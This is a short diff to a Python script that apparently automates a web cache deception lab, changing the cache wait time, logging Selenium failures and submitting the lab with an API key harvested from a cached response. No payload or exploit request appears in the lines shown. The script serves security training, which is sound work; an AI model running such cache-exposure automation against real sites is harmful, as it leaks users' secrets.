@@ -371,7 +371,7 @@ for i in range(0, 30):
                 "Successfully completed the exploit delivery.",
             )
 
-            time_to_wait = 10 + i
+            time_to_wait = cache_max_age + i
 
             print_step(
                 "WAITING FOR CACHE EXPOSURE",
@@ -402,5 +402,20 @@ for i in range(0, 30):
                 )
                 time.sleep(10)
                 break
+        else:
+            print_step(
+                "SELENIUM AUTOMATION",
+                "Failed to complete.",
+            )
+            
     print_step("RETRYING WITHIN CACHE LIFETIME with i=" + str(i), f"GET {url_with_extension} to check if the cache is still valid.")
     time.sleep(5)
+
+############################
+# TIME TO SUBMIT THE LAB
+# with selenium
+############################
+
+print_step("SUBMITTING THE LAB", f"Submitting the lab with the discovered API key {api_keys[0]} to check if the exploit was successful.")
+
+start_selenium(lab_id, exploit=False, soluzione=api_keys[0] if api_keys else "")
